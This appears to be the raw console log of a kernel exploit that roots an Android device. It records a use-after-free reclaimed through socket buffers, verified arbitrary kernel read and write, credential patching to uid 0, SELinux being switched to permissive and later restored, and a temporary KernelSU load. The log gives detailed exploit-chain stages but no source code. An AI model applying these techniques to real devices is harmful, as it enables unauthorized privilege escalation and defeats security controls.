+17:53:15 [*] page 278 ino=196426 pa=0x8db1dc000 kva=0xffffff885b1dc000
+17:53:15 [*] page 279 ino=196426 pa=0x8b0c84000 kva=0xffffff8830c84000
+17:53:15 [*] page 280 ino=196426 pa=0x96e143000 kva=0xffffff88ee143000
+17:53:15 [*] page 281 ino=196426 pa=0x96e14a000 kva=0xffffff88ee14a000
+17:53:15 [*] page 282 ino=196426 pa=0x96e14f000 kva=0xffffff88ee14f000
+17:53:15 [*] page 283 ino=196426 pa=0x96e155000 kva=0xffffff88ee155000
+17:53:15 [*] page 284 ino=196426 pa=0x96e166000 kva=0xffffff88ee166000
+17:53:15 [*] page 285 ino=196426 pa=0xa60fda000 kva=0xffffff89e0fda000
+17:53:15 [*] page 286 ino=196426 pa=0xa2a950000 kva=0xffffff89aa950000
+17:53:15 [*] page 287 ino=196426 pa=0xa72dea000 kva=0xffffff89f2dea000
+17:53:15 [*] page 288 ino=196426 pa=0x9c5bf6000 kva=0xffffff8945bf6000
+17:53:15 [*] page 289 ino=196426 pa=0x9d8823000 kva=0xffffff8958823000
+17:53:15 [*] page 290 ino=196426 pa=0xa72de9000 kva=0xffffff89f2de9000
+17:53:15 [*] page 291 ino=196426 pa=0xa60fd9000 kva=0xffffff89e0fd9000
+17:53:15 [*] page 292 ino=196426 pa=0x9e4f1d000 kva=0xffffff8964f1d000
+17:53:15 [*] page 293 ino=196426 pa=0x96e042000 kva=0xffffff88ee042000
+17:53:15 [*] page 294 ino=196426 pa=0x891177000 kva=0xffffff8811177000
+17:53:15 [*] page 295 ino=196426 pa=0xa60fe8000 kva=0xffffff89e0fe8000
+17:53:15 [*] page 296 ino=196426 pa=0x960811000 kva=0xffffff88e0811000
+17:53:15 [*] page 297 ino=196426 pa=0x95a638000 kva=0xffffff88da638000
+17:53:15 [*] page 298 ino=196426 pa=0x9f7c39000 kva=0xffffff8977c39000
+17:53:15 [*] page 299 ino=196426 pa=0x935391000 kva=0xffffff88b5391000
+17:53:15 [*] page 300 ino=196426 pa=0x9f7e51000 kva=0xffffff8977e51000
+17:53:15 [*] page 301 ino=196426 pa=0xa09280000 kva=0xffffff8989280000
+17:53:15 [*] page 302 ino=196426 pa=0x9c5120000 kva=0xffffff8945120000
+17:53:15 [*] page 303 ino=196426 pa=0x96e036000 kva=0xffffff88ee036000
+17:53:15 [*] page 304 ino=196426 pa=0xa5f01a000 kva=0xffffff89df01a000
+17:53:15 [*] page 305 ino=196426 pa=0x96e03e000 kva=0xffffff88ee03e000
+17:53:15 [*] page 306 ino=196426 pa=0x96c4be000 kva=0xffffff88ec4be000
+17:53:15 [*] page 307 ino=196426 pa=0x9c43fc000 kva=0xffffff89443fc000
+17:53:15 [*] page 308 ino=196426 pa=0x9f7c7d000 kva=0xffffff8977c7d000
+17:53:15 [*] page 309 ino=196426 pa=0x9fd2f9000 kva=0xffffff897d2f9000
+17:53:15 [*] page 310 ino=196426 pa=0x9fa2f5000 kva=0xffffff897a2f5000
+17:53:15 [*] page 311 ino=196426 pa=0x9fd5c4000 kva=0xffffff897d5c4000
+17:53:15 [*] page 312 ino=196426 pa=0x900e81000 kva=0xffffff8880e81000
+17:53:15 [*] page 313 ino=196426 pa=0xa4ffd6000 kva=0xffffff89cffd6000
+17:53:15 [*] page 314 ino=196426 pa=0x9c55cd000 kva=0xffffff89455cd000
+17:53:15 [*] page 315 ino=196426 pa=0x9c55cf000 kva=0xffffff89455cf000
+17:53:15 [*] page 316 ino=196426 pa=0x9c55d0000 kva=0xffffff89455d0000
+17:53:15 [*] page 317 ino=196426 pa=0x9c55d3000 kva=0xffffff89455d3000
+17:53:15 [*] page 318 ino=196426 pa=0x9d9c29000 kva=0xffffff8959c29000
+17:53:15 [*] page 319 ino=196426 pa=0x9c55ef000 kva=0xffffff89455ef000
+17:53:15 [*] page 320 ino=196426 pa=0x9c5602000 kva=0xffffff8945602000
+17:53:15 [*] page 321 ino=196426 pa=0xa60de1000 kva=0xffffff89e0de1000
+17:53:15 [*] page 322 ino=196426 pa=0xe027b000 kva=0xffffff806027b000
+17:53:15 [*] page 323 ino=196426 pa=0xa4ff89000 kva=0xffffff89cff89000
+17:53:15 [*] page 324 ino=196426 pa=0x9e4d1d000 kva=0xffffff8964d1d000
+17:53:15 [*] page 325 ino=196426 pa=0x9e04de000 kva=0xffffff89604de000
+17:53:15 [*] page 326 ino=196426 pa=0x9e04d6000 kva=0xffffff89604d6000
+17:53:15 [*] page 327 ino=196426 pa=0x9e05f8000 kva=0xffffff89605f8000
+17:53:15 [*] page 328 ino=196426 pa=0x9b70b4000 kva=0xffffff89370b4000
+17:53:15 [*] page 329 ino=196426 pa=0x9b70b1000 kva=0xffffff89370b1000
+17:53:15 [*] page 330 ino=196426 pa=0x9e21fe000 kva=0xffffff89621fe000
+17:53:15 [*] page 331 ino=196426 pa=0xcdbf4000 kva=0xffffff804dbf4000
+17:53:15 [*] page 332 ino=196426 pa=0x9968dd000 kva=0xffffff89168dd000
+17:53:15 [*] page 333 ino=196426 pa=0xaa57ff000 kva=0xffffff8a257ff000
+17:53:15 [*] page 334 ino=196426 pa=0xa66c02000 kva=0xffffff89e6c02000
+17:53:15 [*] page 335 ino=196426 pa=0x9019bb000 kva=0xffffff88819bb000
+17:53:15 [*] page 336 ino=196426 pa=0x8b0ccd000 kva=0xffffff8830ccd000
+17:53:15 [*] page 337 ino=196426 pa=0xafe82b000 kva=0xffffff8a7e82b000
+17:53:15 [*] page 338 ino=196426 pa=0x8cc600000 kva=0xffffff884c600000
+17:53:15 [*] page 339 ino=196426 pa=0x96c91c000 kva=0xffffff88ec91c000
+17:53:15 [*] page 340 ino=196426 pa=0x9bf168000 kva=0xffffff893f168000
+17:53:15 [*] page 341 ino=196426 pa=0x8dbea9000 kva=0xffffff885bea9000
+17:53:15 [*] page 342 ino=196426 pa=0x8dcbc8000 kva=0xffffff885cbc8000
+17:53:15 [*] page 343 ino=196426 pa=0x8d588b000 kva=0xffffff885588b000
+17:53:15 [*] page 344 ino=196426 pa=0x8d588c000 kva=0xffffff885588c000
+17:53:15 [*] page 345 ino=196426 pa=0x8e2818000 kva=0xffffff8862818000
+17:53:15 [*] page 346 ino=196426 pa=0x9c4fc8000 kva=0xffffff8944fc8000
+17:53:15 [*] page 347 ino=196426 pa=0x9c4fc5000 kva=0xffffff8944fc5000
+17:53:15 [*] page 348 ino=196426 pa=0x8db2e6000 kva=0xffffff885b2e6000
+17:53:15 [*] page 349 ino=196426 pa=0x9c4ae9000 kva=0xffffff8944ae9000
+17:53:15 [*] page 350 ino=196426 pa=0x9c4aea000 kva=0xffffff8944aea000
+17:53:15 [*] page 351 ino=196426 pa=0x9d9ef1000 kva=0xffffff8959ef1000
+17:53:15 [*] page 352 ino=196426 pa=0x9b8988000 kva=0xffffff8938988000
+17:53:15 [*] page 353 ino=196426 pa=0xa5deb1000 kva=0xffffff89ddeb1000
+17:53:15 [*] page 354 ino=196426 pa=0x9ef847000 kva=0xffffff896f847000
+17:53:15 [*] page 355 ino=196426 pa=0x9fd7ac000 kva=0xffffff897d7ac000
+17:53:15 [*] page 356 ino=196426 pa=0x955451000 kva=0xffffff88d5451000
+17:53:15 [*] page 357 ino=196426 pa=0x96e0fd000 kva=0xffffff88ee0fd000
+17:53:15 [*] page 358 ino=196426 pa=0x96e063000 kva=0xffffff88ee063000
+17:53:15 [*] page 359 ino=196426 pa=0x916c04000 kva=0xffffff8896c04000
+17:53:15 [*] page 360 ino=196426 pa=0xa23cc7000 kva=0xffffff89a3cc7000
+17:53:15 [*] page 361 ino=196426 pa=0x900ac0000 kva=0xffffff8880ac0000
+17:53:15 [*] page 362 ino=196426 pa=0x89c33c000 kva=0xffffff881c33c000
+17:53:15 [*] page 363 ino=196426 pa=0x9ebc51000 kva=0xffffff896bc51000
+17:53:15 [*] page 364 ino=196426 pa=0x9f6d69000 kva=0xffffff8976d69000
+17:53:15 [*] page 365 ino=196426 pa=0x9f7faa000 kva=0xffffff8977faa000
+17:53:15 [*] page 366 ino=196426 pa=0xa4ff8c000 kva=0xffffff89cff8c000
+17:53:15 [*] page 367 ino=196426 pa=0xa5f336000 kva=0xffffff89df336000
+17:53:15 [*] page 368 ino=196426 pa=0x8b48cd000 kva=0xffffff88348cd000
+17:53:15 [*] page 369 ino=196426 pa=0x9c58c5000 kva=0xffffff89458c5000
+17:53:15 [*] page 370 ino=196426 pa=0x9f6f71000 kva=0xffffff8976f71000
+17:53:15 [*] page 371 ino=196426 pa=0x96f796000 kva=0xffffff88ef796000
+17:53:15 [*] page 372 ino=196426 pa=0xa13b36000 kva=0xffffff8993b36000
+17:53:15 [*] page 373 ino=196426 pa=0xaa2b86000 kva=0xffffff8a22b86000
+17:53:15 [*] page 374 ino=196426 pa=0xa3abed000 kva=0xffffff89babed000
+17:53:15 [*] page 375 ino=196426 pa=0xa34ad3000 kva=0xffffff89b4ad3000
+17:53:15 [*] page 376 ino=196426 pa=0x9c4c76000 kva=0xffffff8944c76000
+17:53:15 [*] page 377 ino=196426 pa=0x970bd7000 kva=0xffffff88f0bd7000
+17:53:15 [*] page 378 ino=196426 pa=0x969faa000 kva=0xffffff88e9faa000
+17:53:15 [*] page 379 ino=196426 pa=0xaa5446000 kva=0xffffff8a25446000
+17:53:15 [*] page 380 ino=196426 pa=0x9bed71000 kva=0xffffff893ed71000
+17:53:15 [*] page 381 ino=196426 pa=0xa3371d000 kva=0xffffff89b371d000
+17:53:15 [*] page 382 ino=196426 pa=0xa5dd65000 kva=0xffffff89ddd65000
+17:53:15 [*] page 383 ino=196426 pa=0x93cdf7000 kva=0xffffff88bcdf7000
+17:53:15 [*] page 384 ino=196426 pa=0x93cdef000 kva=0xffffff88bcdef000
+17:53:15 [*] page 385 ino=196426 pa=0x93cdeb000 kva=0xffffff88bcdeb000
+17:53:15 [*] page 386 ino=196426 pa=0x93cde7000 kva=0xffffff88bcde7000
+17:53:15 [*] page 387 ino=196426 pa=0x9411c9000 kva=0xffffff88c11c9000
+17:53:15 [*] page 388 ino=196426 pa=0x9fa2e2000 kva=0xffffff897a2e2000
+17:53:15 [*] page 389 ino=196426 pa=0x8918d1000 kva=0xffffff88118d1000
+17:53:15 [*] page 390 ino=196426 pa=0x94daf9000 kva=0xffffff88cdaf9000
+17:53:15 [*] page 391 ino=196426 pa=0x95a429000 kva=0xffffff88da429000
+17:53:15 [*] page 392 ino=196426 pa=0x96e15d000 kva=0xffffff88ee15d000
+17:53:15 [*] page 393 ino=196426 pa=0x93cdda000 kva=0xffffff88bcdda000
+17:53:15 [*] page 394 ino=196426 pa=0x916e23000 kva=0xffffff8896e23000
+17:53:15 [*] page 395 ino=196426 pa=0xa67f74000 kva=0xffffff89e7f74000
+17:53:15 [*] page 396 ino=196426 pa=0xa67f5d000 kva=0xffffff89e7f5d000
+17:53:15 [*] page 397 ino=196426 pa=0xa67f4d000 kva=0xffffff89e7f4d000
+17:53:15 [*] page 398 ino=196426 pa=0xa67f34000 kva=0xffffff89e7f34000
+17:53:15 [*] page 399 ino=196426 pa=0x8f72a7000 kva=0xffffff88772a7000
+17:53:15 [*] page 400 ino=196426 pa=0x97487f000 kva=0xffffff88f487f000
+17:53:15 [*] page 401 ino=196426 pa=0x9fa1b0000 kva=0xffffff897a1b0000
+17:53:15 [*] page 402 ino=196426 pa=0xa67f69000 kva=0xffffff89e7f69000
+17:53:15 [*] page 403 ino=196426 pa=0x976f55000 kva=0xffffff88f6f55000
+17:53:15 [*] page 404 ino=196426 pa=0x96e60a000 kva=0xffffff88ee60a000
+17:53:15 [*] page 405 ino=196426 pa=0xa5f1e6000 kva=0xffffff89df1e6000
+17:53:15 [*] page 406 ino=196426 pa=0x8db2ae000 kva=0xffffff885b2ae000
+17:53:15 [*] page 407 ino=196426 pa=0x9b781c000 kva=0xffffff893781c000
+17:53:15 [*] page 408 ino=196426 pa=0x901e1c000 kva=0xffffff8881e1c000
+17:53:15 [*] page 409 ino=196426 pa=0x88e795000 kva=0xffffff880e795000
+17:53:15 [*] page 410 ino=196426 pa=0x902e65000 kva=0xffffff8882e65000
+17:53:15 [*] page 411 ino=196426 pa=0x901e68000 kva=0xffffff8881e68000
+17:53:15 [*] page 412 ino=196426 pa=0x901e64000 kva=0xffffff8881e64000
+17:53:15 [*] page 413 ino=196426 pa=0x9fa1c2000 kva=0xffffff897a1c2000
+17:53:15 [*] page 414 ino=196426 pa=0x9bf0c5000 kva=0xffffff893f0c5000
+17:53:15 [*] page 415 ino=196426 pa=0xa0e63e000 kva=0xffffff898e63e000
+17:53:15 [*] page 416 ino=196426 pa=0x93cd7a000 kva=0xffffff88bcd7a000
+17:53:15 [*] page 417 ino=196426 pa=0x93cd74000 kva=0xffffff88bcd74000
+17:53:15 [*] page 418 ino=196426 pa=0xa66fc8000 kva=0xffffff89e6fc8000
+17:53:15 [*] page 419 ino=196426 pa=0xa64f70000 kva=0xffffff89e4f70000
+17:53:15 [*] page 420 ino=196426 pa=0xa5432b000 kva=0xffffff89d432b000
+17:53:15 [*] page 421 ino=196426 pa=0x96aafc000 kva=0xffffff88eaafc000
+17:53:15 [*] page 422 ino=196426 pa=0x9556fd000 kva=0xffffff88d56fd000
+17:53:15 [*] page 423 ino=196426 pa=0x955464000 kva=0xffffff88d5464000
+17:53:15 [*] page 424 ino=196426 pa=0x969f09000 kva=0xffffff88e9f09000
+17:53:15 [*] page 425 ino=196426 pa=0x96e649000 kva=0xffffff88ee649000
+17:53:15 [*] page 426 ino=196426 pa=0x976e9a000 kva=0xffffff88f6e9a000
+17:53:15 [*] page 427 ino=196426 pa=0xa72dc6000 kva=0xffffff89f2dc6000
+17:53:15 [*] page 428 ino=196426 pa=0x9c1eea000 kva=0xffffff8941eea000
+17:53:15 [*] page 429 ino=196426 pa=0xa5ab2f000 kva=0xffffff89dab2f000
+17:53:15 [*] page 430 ino=196426 pa=0xa3c368000 kva=0xffffff89bc368000
+17:53:15 [*] page 431 ino=196426 pa=0xa60cb2000 kva=0xffffff89e0cb2000
+17:53:15 [*] page 432 ino=196426 pa=0xa3c363000 kva=0xffffff89bc363000
+17:53:15 [*] page 433 ino=196426 pa=0xa6f9de000 kva=0xffffff89ef9de000
+17:53:15 [*] page 434 ino=196426 pa=0x9b894d000 kva=0xffffff893894d000
+17:53:15 [*] page 435 ino=196426 pa=0x9b8830000 kva=0xffffff8938830000
+17:53:15 [*] page 436 ino=196426 pa=0xa72fc0000 kva=0xffffff89f2fc0000
+17:53:15 [*] page 437 ino=196426 pa=0x9b8952000 kva=0xffffff8938952000
+17:53:15 [*] page 438 ino=196426 pa=0xa54175000 kva=0xffffff89d4175000
+17:53:15 [*] page 439 ino=196426 pa=0xa2ab2c000 kva=0xffffff89aab2c000
+17:53:15 [*] page 440 ino=196426 pa=0x9c20c2000 kva=0xffffff89420c2000
+17:53:15 [*] page 441 ino=196426 pa=0x9f4e29000 kva=0xffffff8974e29000
+17:53:15 [*] page 442 ino=196426 pa=0x9c5462000 kva=0xffffff8945462000
+17:53:15 [*] page 443 ino=196426 pa=0xa67f2d000 kva=0xffffff89e7f2d000
+17:53:15 [*] page 444 ino=196426 pa=0xa67f8f000 kva=0xffffff89e7f8f000
+17:53:15 [*] page 445 ino=196426 pa=0xa5ab32000 kva=0xffffff89dab32000
+17:53:15 [*] page 446 ino=196426 pa=0xa67fe2000 kva=0xffffff89e7fe2000
+17:53:15 [*] page 447 ino=196426 pa=0xa67fdb000 kva=0xffffff89e7fdb000
+17:53:15 [*] page 448 ino=196426 pa=0x9f59fb000 kva=0xffffff89759fb000
+17:53:15 [*] page 449 ino=196426 pa=0xaa561d000 kva=0xffffff8a2561d000
+17:53:15 [*] page 450 ino=196426 pa=0xa0e63b000 kva=0xffffff898e63b000
+17:53:15 [*] page 451 ino=196426 pa=0x941097000 kva=0xffffff88c1097000
+17:53:15 [*] page 452 ino=196426 pa=0xa3c2f5000 kva=0xffffff89bc2f5000
+17:53:15 [*] page 453 ino=196426 pa=0x955541000 kva=0xffffff88d5541000
+17:53:15 [*] page 454 ino=196426 pa=0x9f6f53000 kva=0xffffff8976f53000
+17:53:15 [*] page 455 ino=196426 pa=0xa522b2000 kva=0xffffff89d22b2000
+17:53:15 [*] page 456 ino=196426 pa=0x93cd72000 kva=0xffffff88bcd72000
+17:53:15 [*] page 457 ino=196426 pa=0xa2a8a2000 kva=0xffffff89aa8a2000
+17:53:15 [*] page 458 ino=196426 pa=0xa6fae8000 kva=0xffffff89efae8000
+17:53:15 [*] page 459 ino=196426 pa=0x9009a4000 kva=0xffffff88809a4000
+17:53:15 [*] page 460 ino=196426 pa=0x9556f4000 kva=0xffffff88d56f4000
+17:53:15 [*] page 461 ino=196426 pa=0x9ce2f2000 kva=0xffffff894e2f2000
+17:53:15 [*] page 462 ino=196426 pa=0x9c5a75000 kva=0xffffff8945a75000
+17:53:15 [*] page 463 ino=196426 pa=0x9b8fbe000 kva=0xffffff8938fbe000
+17:53:15 [*] page 464 ino=196426 pa=0x900b30000 kva=0xffffff8880b30000
+17:53:15 [*] page 465 ino=196426 pa=0x93cd76000 kva=0xffffff88bcd76000
+17:53:15 [*] page 466 ino=196426 pa=0xa64f73000 kva=0xffffff89e4f73000
+17:53:15 [*] page 467 ino=196426 pa=0x93cd79000 kva=0xffffff88bcd79000
+17:53:15 [*] page 468 ino=196426 pa=0xcf53e000 kva=0xffffff804f53e000
+17:53:15 [*] page 469 ino=196426 pa=0x900800000 kva=0xffffff8880800000
+17:53:15 [*] page 470 ino=196426 pa=0x9efbbf000 kva=0xffffff896fbbf000
+17:53:15 [*] page 471 ino=196426 pa=0x96cb5c000 kva=0xffffff88ecb5c000
+17:53:15 [*] page 472 ino=196426 pa=0x900fa4000 kva=0xffffff8880fa4000
+17:53:15 [*] page 473 ino=196426 pa=0x8dbd57000 kva=0xffffff885bd57000
+17:53:15 [*] page 474 ino=196426 pa=0x96cbbc000 kva=0xffffff88ecbbc000
+17:53:15 [*] page 475 ino=196426 pa=0x96cc15000 kva=0xffffff88ecc15000
+17:53:15 [*] page 476 ino=196426 pa=0x9428e8000 kva=0xffffff88c28e8000
+17:53:15 [*] page 477 ino=196426 pa=0x9c1edd000 kva=0xffffff8941edd000
+17:53:15 [*] page 478 ino=196426 pa=0x96d4eb000 kva=0xffffff88ed4eb000
+17:53:15 [*] page 479 ino=196426 pa=0x9c1edf000 kva=0xffffff8941edf000
+17:53:15 [*] page 480 ino=196426 pa=0xbe511000 kva=0xffffff803e511000
+17:53:15 [*] page 481 ino=196426 pa=0x96f4c8000 kva=0xffffff88ef4c8000
+17:53:15 [*] page 482 ino=196426 pa=0x9fa11f000 kva=0xffffff897a11f000
+17:53:15 [*] page 483 ino=196426 pa=0x90315c000 kva=0xffffff888315c000
+17:53:15 [*] page 484 ino=196426 pa=0x900e0c000 kva=0xffffff8880e0c000
+17:53:15 [*] page 485 ino=196426 pa=0xa4fe04000 kva=0xffffff89cfe04000
+17:53:15 [*] page 486 ino=196426 pa=0x93cd28000 kva=0xffffff88bcd28000
+17:53:15 [*] page 487 ino=196426 pa=0x9fd79f000 kva=0xffffff897d79f000
+17:53:15 [*] page 488 ino=196426 pa=0x898bc6000 kva=0xffffff8818bc6000
+17:53:15 [*] page 489 ino=196426 pa=0xcf652000 kva=0xffffff804f652000
+17:53:15 [*] page 490 ino=196426 pa=0xa581ad000 kva=0xffffff89d81ad000
+17:53:15 [*] page 491 ino=196426 pa=0x976a99000 kva=0xffffff88f6a99000
+17:53:15 [*] page 492 ino=196426 pa=0x96e6fd000 kva=0xffffff88ee6fd000
+17:53:15 [*] page 493 ino=196426 pa=0x96eca4000 kva=0xffffff88eeca4000
+17:53:15 [*] page 494 ino=196426 pa=0x9c4e82000 kva=0xffffff8944e82000
+17:53:15 [*] page 495 ino=196426 pa=0x9bf248000 kva=0xffffff893f248000
+17:53:15 [*] page 496 ino=196426 pa=0x96d462000 kva=0xffffff88ed462000
+17:53:15 [*] page 497 ino=196426 pa=0x996a07000 kva=0xffffff8916a07000
+17:53:15 [*] page 498 ino=196426 pa=0x8c5a3a000 kva=0xffffff8845a3a000
+17:53:15 [*] page 499 ino=196426 pa=0x8c77f3000 kva=0xffffff88477f3000
+17:53:15 [*] page 500 ino=196426 pa=0x88f48a000 kva=0xffffff880f48a000
+17:53:15 [*] page 501 ino=196426 pa=0x96c2bc000 kva=0xffffff88ec2bc000
+17:53:15 [*] page 502 ino=196426 pa=0x96d46f000 kva=0xffffff88ed46f000
+17:53:15 [*] page 503 ino=196426 pa=0x8cd8fa000 kva=0xffffff884d8fa000
+17:53:15 [*] page 504 ino=196426 pa=0x96d471000 kva=0xffffff88ed471000
+17:53:15 [*] page 505 ino=196426 pa=0x96d47b000 kva=0xffffff88ed47b000
+17:53:15 [*] page 506 ino=196426 pa=0x96f6b3000 kva=0xffffff88ef6b3000
+17:53:15 [*] page 507 ino=196426 pa=0xcd9ea000 kva=0xffffff804d9ea000
+17:53:15 [*] page 508 ino=196426 pa=0x8dbedd000 kva=0xffffff885bedd000
+17:53:15 [*] page 509 ino=196426 pa=0x8c75b7000 kva=0xffffff88475b7000
+17:53:15 [*] page 510 ino=196426 pa=0x9c19f9000 kva=0xffffff89419f9000
+17:53:15 [*] page 511 ino=196426 pa=0x9bf3ed000 kva=0xffffff893f3ed000
+17:53:15 [*] mmap ok, mlock rc=0
+17:53:15 [*] mapped page contents match
+17:53:15 [*] sockets: 576 pairs; page 0 = 0xffffff894af63000, page 1 = 0xffffff887729d000
+17:53:15 [*] decoys: inputs 14 -> 62 in 38535 us
+17:53:15 [*] touch: UHID_START+1532us registered+4109us destroy-write 4178us; main sent 600 in 379us; threads done=8 at+4557us
+17:53:16 [*] skbs scanned: 12017 modified: 1 -> holder: set=8 sock=0
+17:53:16 [+] dangling input_dev reclaimed by skb of set 8 socket 0
+17:53:16 [*] vals[0]=0x1000e0005 vals[1]=0x0
+17:53:16 [+] UAF channel alive
+17:53:16 [*] self read: sec=-1 usec=999999 (expect -1 / 999999), value byte=0
+17:53:16 [+] evdev read gadget works
+17:53:16 [*] image read @kbase+0x11d1a9 = 0xe8d538411717fc88 (expect 0xe8d538411717fc88) fires=4
+17:53:16 [+] arbitrary read verified against the kernel image
+17:53:16 [*] page write (slot page 95 = 0xffffff894af5e000 -> page 0): 0x11223344 0xabcde | 0x1000e0005 | 0x0 0x0
+17:53:16 [+] arbitrary write verified
+17:53:16 [dbg] task[0] 0xffffff88bbbd42c0 comm="kworke"
+17:53:16 [dbg] task[1] 0xffffff89441cc2c0 comm="kworke"
+17:53:16 [dbg] task[2] 0xffffff88b37f5900 comm="kworke"
+17:53:16 [dbg] task[3] 0xffffff88b37f2c80 comm="kworke"
+17:53:16 [dbg] task[4] 0xffffff8975921640 comm="kworke"
+17:53:16 [dbg] task[5] 0xffffff8975925900 comm="kworke"
+17:53:16 [dbg] task[6] 0xffffff89759242c0 comm="kworke"
+17:53:16 [dbg] task[7] 0xffffff88da610000 comm="kworke"
+17:53:16 [dbg] task[8] 0xffffff898e4ad900 comm="kworke"
+17:53:16 [dbg] task[9] 0xffffff897d6e5900 comm="kworke"
+17:53:16 [dbg] task[10] 0xffffff88ebe91640 comm="kworke"
+17:53:16 [dbg] task[11] 0xffffff88ebe942c0 comm="kworke"
+17:53:16 [dbg] task[12] 0xffffff897d6e0000 comm="kworke"
+17:53:16 [dbg] task[13] 0xffffff88ebe95900 comm="kworke"
+17:53:16 [dbg] task[14] 0xffffff88da681640 comm="kworke"
+17:53:16 [dbg] task[15] 0xffffff88bbbc8000 comm="kworke"
+17:53:16 [dbg] task[16] 0xffffff89ddffac80 comm="zkex32"
+17:53:16 [+] task_struct=0xffffff89ddffac80 fires=39
+17:53:16 [dbg] init_cred.security=0xffffff801959d400 blob+4=0x100000000 -> selinux part at +8
+17:53:16 [dbg] cap_bset=0x8000c0
+17:53:16 [*] cred=0xffffff8a7c355240 real_cred=0xffffff8a7c355240 blob=0xffffff88e45e5f00 tsec=0xffffff88e45e5f08 sid(shell)=2487 fires=46
+17:53:16 [dbg] first task 0xffffff801f08ac80 comm="init"
+17:53:16 [*] init: task=0xffffff801f08ac80 cred=0xffffff88f6be3780 tsec=0xffffff88ef716ba8 sid(init)=83 fires=52
+17:53:16 [*] after cred patch: uid=0 euid=0 gid=0 egid=0
+17:53:16 [+] uid 0 with full capabilities
+17:53:16 [dbg] kimage_voffset=0xffffffd3c7600000 image at pa 0xc5d00000 -> selinux_state alias 0xffffff80484c69a0
+17:53:16 [dbg] state W1 R=0xffffff80484c69a0 win=0x100000101010010
+17:53:16 [dbg] r0=0x10000010101
+17:53:16 [dbg] state W2 R=0xffffff80484c69a2 win=0x1000000fec8 amb
+17:53:16 [dbg] r1=0x1000001
+17:53:16 [dbg] state W3 R=0xffffff80484c69a4 win=0x100000000ffff68 amb
+17:53:16 [dbg] r2=0x10000000100
+17:53:16 [dbg] state W4 R=0xffffff80484c69a6 win=0x100fffffffe50 amb
+17:53:16 [dbg] r3=0x101000000
+17:53:16 [dbg] selinux_state before: enforcing=1 initialized=1 policycap[0..8]="111001000" netlink_route=1 netlink_getneigh=1 pad=000
+17:53:16 [dbg] state W1 R=0xffffff80484c69a0 win=0x1000001000100e8
+17:53:16 [dbg] r0=0x10000010001
+17:53:16 [dbg] state W2 R=0xffffff80484c69a2 win=0x1000000fec8 amb
+17:53:16 [dbg] r1=0x1000001
+17:53:16 [dbg] state W3 R=0xffffff80484c69a4 win=0x100000000ffff68 amb
+17:53:16 [dbg] r2=0x10000000100
+17:53:16 [dbg] state W4 R=0xffffff80484c69a6 win=0x100fffffffe50 amb
+17:53:16 [dbg] r3=0x101000000
+17:53:16 [dbg] selinux_state after: enforcing=0 initialized=1 policycap[0..8]="101001000" netlink_route=1 netlink_getneigh=1 pad=000
+17:53:16 [+] SELinux permissive, fires=66
+17:53:16 [*] waiting for the stage script (pid 12871)
+17:53:16 [ksu] begin uid=0 selinux=Permissive pkg=me.weishu.kernelsu kmi=android16-6.12
+17:53:16 [ksu] context=u:r:shell:s0
+17:53:16 CapInh:	0000000000000000
+17:53:16 CapPrm:	000001ffffffffff
+17:53:16 CapEff:	000001ffffffffff
+17:53:16 CapBnd:	000001ffffffffff
+17:53:16 CapAmb:	0000000000000000
+17:53:16 Seccomp:	0
+17:53:16 Seccomp_filters:	0
+17:53:16 [ksu] manager=me.weishu.kernelsu ksud=/data/app/~~GM5N4AXFbsey_nnbHZBh6Q==/me.weishu.kernelsu-fMMg5QUy6nfjT5aF9yqgYw==/lib/arm64/libksud.so version=ksud 3.3.2 (uapi: 7)
+17:53:16 [ksu] policy reload rc=0
+17:53:16 [ksu] late-load --kmi android16-6.12 --allow-shell --package-name me.weishu.kernelsu
+17:53:16 [ksu] late-load rc=0
+17:53:16 [ksu] late-load --kmi android16-6.12 --package-name me.weishu.kernelsu
+17:53:16 [ksu] late-load rc=0
+17:53:16 [ksu] uapi manager=7 kernel=7 preloaded=0
+17:53:16 KSU_LOADED
+17:53:16 [ksu] enforce=Enforcing
+17:53:16 [*] script finished in 737 ms, status=0x0
+17:53:16 [dbg] post-script: enforcing=1 initialized=1 policycap[0..1]=257
+17:53:16 [*] enforcing already reads 1: nothing to write
+17:53:16 [+] KernelSU is loaded
+17:53:16 [*] stage 6 done, SELinux enforcing again
+17:53:16 [*] exp process exited rc=0 (.zkal bytes=36163)
+17:53:16 [*] attempt summary: kbase=true arbRead=true arbWrite=true uid0=true permissive=true KSU_LOADED=true loaded=true stage6=true KSU_STALE=false KSU_MISSING=false fatal=false rc=0
+17:53:16 [*] KernelSU module loaded; verifying root via su…
+17:53:16 [root] su: uid=0(root) gid=0(root) groups=0(root) context=u:r:ksu:s0 | u:r:ksu:s0Enforcing
+17:53:16 [+] ROOT READY — temporary KernelSU active until reboot
+17:53:16 [*] Do not reboot until you have finished using root; a reboot clears it and resets the boot guard.
+17:53:16 [*] opened manager me.weishu.kernelsu
